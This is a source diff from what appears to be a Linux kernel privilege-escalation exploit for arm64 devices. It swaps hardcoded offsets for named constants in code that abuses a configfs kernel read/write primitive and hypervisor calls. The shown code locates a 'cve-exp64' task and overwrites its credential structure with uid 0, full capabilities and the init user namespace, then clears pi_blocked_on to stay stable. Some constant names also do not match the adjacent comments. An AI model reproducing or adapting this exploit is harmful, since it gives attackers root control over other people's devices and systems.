@@ -306,7 +306,7 @@ static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
 static void gid0_finish_fake_jar(int fd, uint64_t real_jar,
                                  uintptr_t target_sec, uintptr_t fobj) {
   if (target_sec && (target_sec >> 48) == 0xffffULL) {
-    configfs_write_once(fd, fobj + 0x78, &target_sec, sizeof(target_sec));
+    configfs_write_once(fd, fobj + CRED_SECURITY_OFF, &target_sec, sizeof(target_sec));
   }
   uint64_t rj = real_jar;
   configfs_write_once(fd, canon_addr(CRED_JAR_SYM), &rj, sizeof(rj));
@@ -1066,8 +1066,8 @@ static int hvc3_page_held(int fd, uintptr_t va) {
   /* v5.10 struct page: mapping@0x18, index@0x20, private@0x28,
    * _mapcount@0x30 (u32), _refcount@0x34 (u32).  The old 0x08/0x18/0x1c
    * offsets are the pre-5.10 layout and only ever matched by accident. */
-  uint64_t mapping = kernel_read64(fd, page + 0x18);
-  uint64_t mr = kernel_read64(fd, page + 0x30);
+  uint64_t mapping = kernel_read64(fd, page + STRUCT_SLAB_CACHE_OFF);
+  uint64_t mr = kernel_read64(fd, page + STRUCT_PAGE_TYPE_OFF);
   uint32_t mapcount = (uint32_t)mr;
   uint32_t refcount = (uint32_t)(mr >> 32);
   return mapping == 0 && mapcount == 0xffffffffu && refcount >= 1 &&
@@ -1195,12 +1195,12 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
   uintptr_t it = canon_addr(SLIDE_INIT_TASK_IMAGE);
   uintptr_t L = 0;
   uint64_t nx = 0;
-  if (hvc_read_at(&h, it + 0x538, &nx, 8) != 0)
+  if (hvc_read_at(&h, it + TS_TASKS_OFF, &nx, 8) != 0)
     return;
-  for (int g = 0; g < 8192 && nx && nx != it + 0x538; g++) {
+  for (int g = 0; g < 8192 && nx && nx != it + TS_TASKS_OFF; g++) {
     uintptr_t t = (uintptr_t)nx - 0x538;
     uint32_t pid = 0;
-    if (hvc_read_at(&h, t + 0x640, &pid, 4) != 0)
+    if (hvc_read_at(&h, t + TS_PID_OFF, &pid, 4) != 0)
       break;
     if ((int)pid == child) {
       L = t;
@@ -1221,10 +1221,10 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
     if (hvc_read_at(&h, L + off, &e, 8) != 0 || !e || e == L + (uint64_t)off)
       continue;
     uintptr_t T = (uintptr_t)e - off;
-    if (hvc_read_at(&h, T + 0x644, &tgid, 4) != 0 || (int)tgid != child)
+    if (hvc_read_at(&h, T + TS_TGID_OFF, &tgid, 4) != 0 || (int)tgid != child)
       continue;
     memset(cm, 0, sizeof(cm));
-    if (hvc_read_at(&h, T + 0x810, cm, 15) != 0)
+    if (hvc_read_at(&h, T + TS_COMM_OFF, cm, 15) != 0)
       continue;
     if (strncmp(cm, "cve-exp64", 9) == 0) {
       tn = off;
@@ -1245,13 +1245,13 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
      * this build.  Only fall back to the blind window when that slot does
      * not hold our stamped waiter (saves ~120 hvc reads per task). */
     uint64_t P = 0, tk = 0;
-    if (hvc_read_at(&h, T + 0x900, &P, 8) == 0 &&
+    if (hvc_read_at(&h, T + TS_PI_BLOCKED_ON_OFF, &P, 8) == 0 &&
         P >= 0xffffff8000000000ULL && P < 0xffffffc000000000ULL &&
-        hvc_read_at(&h, (uintptr_t)P + 0x30, &tk, 8) == 0 && tk == ft) {
+        hvc_read_at(&h, (uintptr_t)P + FAKE_WAITER_TASK_OFF, &tk, 8) == 0 && tk == ft) {
       uint64_t zero = 0;
-      if (hvc_write_at(&h, T + 0x900, &zero, 8) == 0) {
+      if (hvc_write_at(&h, T + TS_PI_BLOCKED_ON_OFF, &zero, 8) == 0) {
         uint64_t chk = 1;
-        hvc_read_at(&h, T + 0x900, &chk, 8);
+        hvc_read_at(&h, T + TS_PI_BLOCKED_ON_OFF, &chk, 8);
         if (!chk) {
           pr_success("pi_clean: task %016llx pi_blocked_on@+0x%x nulled\n",
                      (unsigned long long)T, 0x900);
@@ -1270,7 +1270,7 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
         break;
       if (P < 0xffffff8000000000ULL || P >= 0xffffffc000000000ULL)
         continue;
-      if (hvc_read_at(&h, (uintptr_t)P + 0x30, &tk, 8) != 0)
+      if (hvc_read_at(&h, (uintptr_t)P + FAKE_WAITER_TASK_OFF, &tk, 8) != 0)
         continue;
       if (tk == ft) {
         uint64_t zero = 0;
@@ -3507,7 +3507,7 @@ int try_cfi_stage(void) {
       configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar,
                          sizeof(real_jar));
       uintptr_t fobj = fobj_p;
-      configfs_read_once(fd, fobj + 0x78, &orig_sec, sizeof(orig_sec));
+      configfs_read_once(fd, fobj + CRED_SECURITY_OFF, &orig_sec, sizeof(orig_sec));
       /* The worker has to reach gid 0 through setresgid(), which
        * requires the inherited (shell) security blob again afterwards.  Stash
        * the pre-SVC_SID pointer in our page so the worker can restore it. */
@@ -3523,17 +3523,17 @@ int try_cfi_stage(void) {
               (unsigned)(hdr[0] >> 32), (unsigned)hdr[1]);
       uint64_t caps = 0x000001ffffffffffULL;
       uint64_t init_ns = 0;
-      configfs_read_once(fd, canon_addr(INIT_CRED) + 0x88, &init_ns,
+      configfs_read_once(fd, canon_addr(INIT_CRED) + CRED_USER_NS_OFF, &init_ns,
                          sizeof(init_ns));
       uint32_t big = 0x40000000u;
-      configfs_write_once(fd, fobj + 0x00, &big, 4);
-      configfs_write_once(fd, fobj + 0x28, &caps, 8);
-      configfs_write_once(fd, fobj + 0x30, &caps, 8);
-      configfs_write_once(fd, fobj + 0x38, &caps, 8);
-      configfs_write_once(fd, fobj + 0x40, &caps, 8);
-      configfs_write_once(fd, fobj + 0x48, &caps, 8);
+      configfs_write_once(fd, fobj + CRED_UID_OFF, &big, 4);
+      configfs_write_once(fd, fobj + CRED_CAP_INHERITABLE_OFF, &caps, 8);
+      configfs_write_once(fd, fobj + CRED_CAP_PERMITTED_OFF, &caps, 8);
+      configfs_write_once(fd, fobj + CRED_CAP_EFFECTIVE_OFF, &caps, 8);
+      configfs_write_once(fd, fobj + CRED_CAP_BSET_OFF, &caps, 8);
+      configfs_write_once(fd, fobj + CRED_CAP_AMBIENT_OFF, &caps, 8);
       if (init_ns) {
-        configfs_write_once(fd, fobj + 0x88, &init_ns, 8);
+        configfs_write_once(fd, fobj + CRED_USER_NS_OFF, &init_ns, 8);
       }
       uint64_t z4 = 0;
       /* Only the uid family is zeroed here; the gid transition is driven by
